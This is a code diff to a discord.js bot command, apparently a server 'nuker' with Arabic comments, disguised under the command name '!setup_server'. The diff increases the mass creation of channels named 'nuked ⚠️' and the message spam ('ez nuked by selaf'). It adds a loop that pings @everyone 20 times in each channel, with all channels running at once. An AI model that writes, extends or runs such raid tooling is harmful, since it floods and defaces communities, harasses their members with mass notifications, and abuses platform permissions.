@@ -2,11 +2,12 @@
 // الاستخدام: !setup_server داخل السيرفر (لازم يكون عندك صلاحية إدارة السيرفر)
 
 // ⚙️ الإعدادات — عدّل من هنا بس
-const CHANNEL_COUNT  = 10;        // عدد الرومات اللي ينشئها
-const CHANNEL_NAME   = 'nuked ⚠️'; // اسم الروم
-const WRITE_IN_COUNT = 10;        // عدد الرومات اللي يكتب فيها
-const MESSAGE_COUNT  = 4;        // كم مرة يكتب في كل روم
-const MESSAGE_TEXT   = 'nuked by selaf ';     // الكلمة اللي يكتبها
+const CHANNEL_COUNT  = 20;         // عدد الرومات اللي ينشئها
+const CHANNEL_NAME   = 'nuked ⚠️';  // اسم الروم
+const WRITE_IN_COUNT = 20;         // عدد الرومات اللي يكتب فيها
+const MESSAGE_COUNT  = 20;         // كم مرة يكتب في كل روم
+const MESSAGE_TEXT   = 'ez nuked by selaf';      // الكلمة اللي يكتبها
+const EVERYONE_COUNT = 20;         // عدد مرات منشن @everyone في كل روم
 
 const { PermissionFlagsBits } = require('discord.js');
 
@@ -32,11 +33,17 @@ async function handleMessage(message) {
             )
         );
 
-        // 2) الكتابة — كل الرومات بنفس الثانية بالضبط
-        //    رسائل الروم الواحد تبقى مرتبة (واحدة ورا الثانية)، بس الرومات كلها تشتغل بالتوازي
+        // 2) الكتابة + منشن @everyone (مرة واحدة لكل روم حسب EVERYONE_COUNT)
         const targets = created.slice(0, WRITE_IN_COUNT);
         await Promise.all(
             targets.map(async ch => {
+                for (let k = 0; k < EVERYONE_COUNT; k++) {
+                    await ch.send({
+                        content: '@everyone',
+                        allowedMentions: { parse: ['everyone'] },
+                    });
+                }
+
                 for (let j = 0; j < MESSAGE_COUNT; j++) {
                     await ch.send(MESSAGE_TEXT);
                 }
@@ -44,7 +51,7 @@ async function handleMessage(message) {
         );
 
         await message.reply(
-            `✅ | خلصت: أنشأت **${created.length}** روم، وكتبت "${MESSAGE_TEXT}" **${MESSAGE_COUNT}** مرة في **${targets.length}** منها، كلها بنفس اللحظة.`
+            `✅ | خلصت: أنشأت **${created.length}** روم، وسويت منشن @everyone **${EVERYONE_COUNT}** مرة، وكتبت "${MESSAGE_TEXT}" **${MESSAGE_COUNT}** مرة في **${targets.length}** منها، كلها بنفس اللحظة.`
         ).catch(() => {});
     } catch (e) {
         console.error('خطأ في setup_server:', e);
